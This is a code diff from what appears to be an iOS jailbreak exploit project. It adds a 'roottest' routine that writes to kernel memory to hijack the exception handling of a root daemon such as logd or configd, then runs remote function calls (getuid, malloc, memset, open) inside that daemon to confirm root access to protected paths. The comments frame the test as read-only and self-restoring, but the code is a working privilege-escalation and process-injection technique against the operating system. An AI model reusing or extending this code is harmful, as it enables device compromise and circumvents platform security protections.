@@ -2005,6 +2005,118 @@ int frankiesl0p_rc_sbtest(void)
     return ok ? 0 : -1;
 }
 
+// ---------------------------------------------------------------------------
+// RC ROOTTEST: read-only privilege probe against a root daemon.
+//
+// The exception session is cross-task, so point it at a root, respawnable
+// daemon instead of SpringBoard (uid 501).  Everything here is read-only:
+// getpid/getuid, then open(O_RDONLY) on root-only paths whose names are
+// planted in the target's heap one byte at a time with remote memset()
+// (we cannot hand the target a pointer into our own address space).
+// The target's exception-actions slot is restored to its pre-test value on
+// both the success and the failure path.  launchd and watchdogd are never
+// offered as candidates: losing either is a panic, not a respawn.
+// ---------------------------------------------------------------------------
+static void rc_remote_string(rc_session *s, uint64_t memsetFn, uint64_t buf,
+                             const char *str, int timeoutMs)
+{
+    size_t n = strlen(str);
+    for (size_t i = 0; i <= n; i++) {
+        rc_session_call(s, memsetFn,
+            (uint64_t[]){buf + i, (uint64_t)(uint8_t)str[i], 1}, 3, timeoutMs);
+    }
+}
+
+static void rc_roottest_restore_actions(uint64_t tro, uint64_t origActions)
+{
+    uint64_t now = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
+    if (now == origActions) return;
+    int w = krw_kwritebuf(tro + RC_TRO_EXC_ACTIONS, &origActions, 8);
+    NSLog(@"[rc] roottest: exc_actions restore w=%d want=%#llx now=%#llx",
+          w, origActions, rc64_safe(tro + RC_TRO_EXC_ACTIONS));
+}
+
+int frankiesl0p_rc_roottest(void)
+{
+    NSLog(@"[rc] roottest start");
+    jbinfo_initialize_boot_constants();
+    libjailbreak_translation_init();
+
+    static const char *cands[] = {"logd", "syslogd", "configd", "powerd",
+                                  "notifyd", "lockdownd", "fseventsd"};
+    uint64_t proc = 0;
+    const char *picked = "";
+    for (size_t i = 0; i < sizeof(cands) / sizeof(cands[0]); i++) {
+        uint64_t p = rc_proc_by_name(cands[i]);
+        uint32_t pid = p ? rc32_safe(p + 0x60) : 0;
+        NSLog(@"[rc] roottest: candidate %-12s proc=%#llx pid=%u", cands[i],
+              p, pid);
+        if (p && pid && !proc) { proc = p; picked = cands[i]; }
+    }
+    if (!proc) {
+        NSLog(@"[rc] roottest: no root daemon candidate found");
+        return -1;
+    }
+    uint64_t task = proc_task(proc);
+    uint64_t threads[32];
+    int nt = rc_task_threads2(task, threads, 32);
+    uint64_t thread = 0, tro = 0;
+    for (int i = 0; i < nt && !thread; i++) {
+        uint64_t t = rc_tro_of(threads[i]);
+        if (t) { thread = threads[i]; tro = t; }
+    }
+    NSLog(@"[rc] roottest: target=%s proc=%#llx task=%#llx threads=%d "
+          "thread=%#llx tro=%#llx", picked, proc, task, nt, thread, tro);
+    if (!thread || !tro) return -1;
+
+    uint64_t origActions = rc64_safe(tro + RC_TRO_EXC_ACTIONS);
+    NSLog(@"[rc] roottest: pre-install exc_actions=%#llx", origActions);
+
+    rc_session s;
+    if (!rc_session_start(&s, thread, tro, task)) {
+        NSLog(@"[rc] roottest: session start failed; restoring exc_actions");
+        rc_roottest_restore_actions(tro, origActions);
+        return -1;
+    }
+
+    uint64_t getpidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getpid");
+    uint64_t getuidFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "getuid");
+    uint64_t mallocFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+    uint64_t memsetFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "memset");
+    uint64_t openFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "open");
+    uint64_t closeFn = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "close");
+
+    uint64_t rpid = rc_session_call(&s, getpidFn, (uint64_t[]){0}, 0, 5000);
+    uint64_t ruid = rc_session_call(&s, getuidFn, (uint64_t[]){0}, 0, 5000);
+    BOOL root = (ruid == 0);
+    NSLog(@"[rc] roottest: remote pid=%llu uid=%llu root=%d", rpid, ruid, root);
+
+    BOOL opened = NO;
+    uint64_t buf = rc_session_call(&s, mallocFn, (uint64_t[]){0x40}, 1, 5000);
+    NSLog(@"[rc] roottest: remote buf=%#llx", buf);
+    if (buf) {
+        static const char *paths[] = {"/private/var/root",
+                                      "/private/var/root/Library",
+                                      "/private/var/db/dyld"};
+        for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++) {
+            rc_remote_string(&s, memsetFn, buf, paths[i], 5000);
+            int32_t fd = (int32_t)rc_session_call(&s, openFn,
+                (uint64_t[]){buf, 0 /* O_RDONLY */, 0}, 2, 5000);
+            NSLog(@"[rc] roottest: open(%s, O_RDONLY) -> fd=%d", paths[i], fd);
+            if (fd >= 0) {
+                opened = YES;
+                rc_session_call(&s, closeFn, (uint64_t[]){fd}, 1, 5000);
+            }
+        }
+    }
+
+    rc_session_stop(&s, 5000);
+    rc_roottest_restore_actions(tro, origActions);
+    mach_port_destruct(mach_task_self(), s.exPort, 0, 0);
+    NSLog(@"[rc] roottest done uid=%llu root=%d opened=%d", ruid, root, opened);
+    return (root && opened) ? 0 : -1;
+}
+
 // Test whether the kernel accepts raw (unsigned) user PC/LR in an exception
 // reply and signs them itself, which would remove the need for the oracle.
 int frankiesl0p_rc_signargtest(void)
